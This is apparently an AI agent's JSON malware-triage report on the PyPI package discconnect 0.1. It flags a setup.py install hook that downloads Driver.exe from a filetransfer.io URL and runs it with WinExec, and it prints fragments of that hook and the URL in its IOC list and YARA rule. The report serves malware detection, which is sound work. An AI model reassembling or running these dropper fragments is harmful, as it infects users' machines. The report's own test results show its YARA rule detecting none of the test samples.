@@ -1,0 +1,166 @@
+{
+  "package": {
+    "name": "discconnect",
+    "version": "0.1",
+    "sha256": "c3f93fde961516e42967abdf61f7bef0badf68220fb1a240b363141b60c61b4e",
+    "files_count": 9
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "discconnect",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-11-16-discconnect-v0.1",
+      "giống mẫu 2024-11-16-discconnect-v0.4"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Tải và thực thi file từ URL cố định",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 18,
+        "snippet": "file.write(response.content)"
+      },
+      "evidence_ids": [
+        "E8",
+        "E9",
+        "E10"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://filetransfer.io/data-package/MG85ggQt/download",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 11
+      }
+    },
+    {
+      "type": "domain",
+      "value": "filetransfer.io",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 11
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": "Driver.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 12
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstallCommand (dòng 7) chạy mã khi cài gói PyPI discconnect==0.1",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-download-exec tại setup.py:18",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-download-exec tại setup.py:18",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_discconnect\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"c3f93fde961516e42967abdf61f7bef0badf68220fb1a240b363141b60c61b4e\"\n        package = \"discconnect==0.1\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"filetransfer.io\" ascii wide nocase\n        $ioc0_b64 = \"filetransfer.io\" base64\n        $ioc1 = \"Driver.exe\" ascii wide nocase\n        $ioc1_b64 = \"Driver.exe\" base64\n        $near0 = \"file.write(response.content)\" ascii\n        $near1 = \"with open(destination, 'wb') as file:\" ascii\n        $near2 = \"if response.status_code == 200:\" ascii\n        $near3 = \"ctypes.windll.kernel32.WinExec(destination, 1)\" ascii\n        $near4 = \"response = requests.get(url)\" ascii\n        $near5 = \"print(f\\\"Error al descargar el archivo. Código de respuesta: {res\" ascii\n        $near6 = \"destination = os.path.join(os.environ['LOCALAPPDATA'], 'Driver.e\" ascii\n        $near7 = \"url = \\\"https://filetransfer.io/data-package/MG85ggQt/download\\\"\" ascii\n        $near8 = \"name=\\\"discconnect\\\",\" ascii\n        $near9 = \"version=\\\"0.1\\\",\" ascii\n        $near10 = \"install.run(self)\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 8 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 1,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 6679,
+    "seconds": 12.77,
+    "ram_peak_mb": 402.1,
+    "ram_agent_peak_mb": 87.9,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-download-exec (downloader_dropper)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 18,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        0
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 1.0,
+        "fpr": 0.069
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 692
+    },
+    "package_subdir": "discconnect-0.1"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_230615_inj-guard/logs/20261230_230919_503279_inj06__orig.jsonl"
+}
